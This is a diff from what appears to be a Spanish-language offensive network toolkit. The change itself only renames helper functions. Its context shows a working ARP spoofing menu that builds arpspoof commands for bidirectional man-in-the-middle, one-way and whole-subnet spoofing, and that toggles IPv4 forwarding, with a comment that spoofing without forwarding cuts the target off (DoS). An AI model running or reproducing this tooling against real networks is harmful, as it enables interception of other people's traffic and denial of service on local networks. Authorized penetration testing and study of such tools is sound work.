@@ -29,7 +29,7 @@ from utilitis.jobs import registerJob
 from config.logEvent import logEvent
 
 
-def _defaultRoute() -> tuple[Optional[str], Optional[str]]:
+def defaultRoute() -> tuple[Optional[str], Optional[str]]:
     """Obtiene la interfaz y el gateway de la ruta por defecto.
 
     Returns:
@@ -71,7 +71,7 @@ def _isValidIp(value: str) -> bool:
         return False
 
 
-def _askIp(prompt: str, default: Optional[str] = None) -> Optional[str]:
+def askIp(prompt: str, default: Optional[str] = None) -> Optional[str]:
     """Pide una IPv4 al usuario, validandola.
 
     Args:
@@ -91,7 +91,7 @@ def _askIp(prompt: str, default: Optional[str] = None) -> Optional[str]:
     return raw
 
 
-def _ipForwardStatus() -> Optional[str]:
+def ipForwardStatus() -> Optional[str]:
     """Lee el estado actual del reenvio IPv4.
 
     Returns:
@@ -108,7 +108,7 @@ def _ipForwardStatus() -> Optional[str]:
         return None
 
 
-def _setIpForward(enabled: bool) -> bool:
+def setIpForward(enabled: bool) -> bool:
     """Activa o desactiva el reenvio de paquetes IPv4.
 
     Sin reenvio, el ARP spoofing deja al objetivo sin conexion (DoS) en lugar
@@ -163,7 +163,7 @@ def _offerJobControl(proc, title: str, jobType: str, command: str, target: str) 
     print(f"{GREEN}[+] Ataque en segundo plano. Gestionalo desde el menu de ataques activos.{RESET}")
 
 
-def _launchSpoof(title: str, jobType: str, command: str, target: str) -> None:
+def launchSpoof(title: str, jobType: str, command: str, target: str) -> None:
     """Lanza un comando de arpspoof en terminal externa y ofrece control.
 
     Args:
@@ -193,11 +193,11 @@ def _mitmBidirectional(iface: str, gatewayIp: str) -> None:
         iface: Interfaz managed conectada a la LAN.
         gatewayIp: IP del gateway.
     """
-    targetIp = _askIp("IP del objetivo")
+    targetIp = askIp("IP del objetivo")
     if not targetIp:
         return
     command = f"arpspoof -i {iface} -t {targetIp} -r {gatewayIp}"
-    _launchSpoof(
+    launchSpoof(
         "ARP spoofing MITM (bidireccional)", "arpspoof-mitm", command,
         f"{targetIp} <-> {gatewayIp} ({iface})",
     )
@@ -213,11 +213,11 @@ def _spoofOneWay(iface: str, gatewayIp: str) -> None:
         iface: Interfaz managed conectada a la LAN.
         gatewayIp: IP del gateway que se suplanta.
     """
-    targetIp = _askIp("IP del objetivo")
+    targetIp = askIp("IP del objetivo")
     if not targetIp:
         return
     command = f"arpspoof -i {iface} -t {targetIp} {gatewayIp}"
-    _launchSpoof(
+    launchSpoof(
         "ARP spoofing (solo objetivo)", "arpspoof-oneway", command,
         f"{targetIp} -> gateway {gatewayIp} ({iface})",
     )
@@ -238,7 +238,7 @@ def _spoofSubnet(iface: str, gatewayIp: str) -> None:
     if confirm not in ("s", "y"):
         return
     command = f"arpspoof -i {iface} {gatewayIp}"
-    _launchSpoof(
+    launchSpoof(
         "ARP spoofing (toda la subred)", "arpspoof-subnet", command,
         f"toda la subred -> gateway {gatewayIp} ({iface})",
     )
@@ -251,7 +251,7 @@ def arpSpoofMenu() -> None:
         input("\nENTER para volver al menu...")
         return
 
-    iface, gatewayIp = _defaultRoute()
+    iface, gatewayIp = defaultRoute()
     if not iface:
         announce(
             "No hay ruta por defecto. Conecta la interfaz a la red (modo managed) antes de usar ARP spoofing.",
@@ -263,12 +263,12 @@ def arpSpoofMenu() -> None:
     print(f"\n{BOLD}ARP spoofing / MITM{RESET}")
     print(f"{YELLOW}[!] AVISO: tecnica disruptiva de capa 3. Solo con autorizacion expresa.{RESET}")
     print(f"{GRAY}    Interfaz detectada: {iface}  |  Gateway: {gatewayIp or 'desconocido'}{RESET}")
-    fwd = _ipForwardStatus()
+    fwd = ipForwardStatus()
     fwdLabel = {"1": f"{GREEN}activado{RESET}", "0": f"{RED}desactivado{RESET}"}.get(fwd, f"{GRAY}desconocido{RESET}")
     print(f"{GRAY}    Reenvio IP (ip_forward): {fwdLabel}{RESET}\n")
 
     # Permitir corregir el gateway autodetectado (o fijarlo si falto).
-    gatewayIp = _askIp("IP del gateway", default=gatewayIp)
+    gatewayIp = askIp("IP del gateway", default=gatewayIp)
     if not gatewayIp:
         input("\nENTER para volver al menu...")
         return
@@ -290,14 +290,14 @@ def arpSpoofMenu() -> None:
     elif choice == "3":
         _spoofSubnet(iface, gatewayIp)
     elif choice == "4":
-        ok = _setIpForward(True)
+        ok = setIpForward(True)
         announce(
             "Reenvio IP activado." if ok else "No se pudo activar el reenvio IP.",
             level="OK" if ok else "ERROR", say=False,
         )
         input("\nENTER para volver al menu...")
     elif choice == "5":
-        ok = _setIpForward(False)
+        ok = setIpForward(False)
         announce(
             "Reenvio IP desactivado." if ok else "No se pudo desactivar el reenvio IP.",
             level="OK" if ok else "ERROR", say=False,
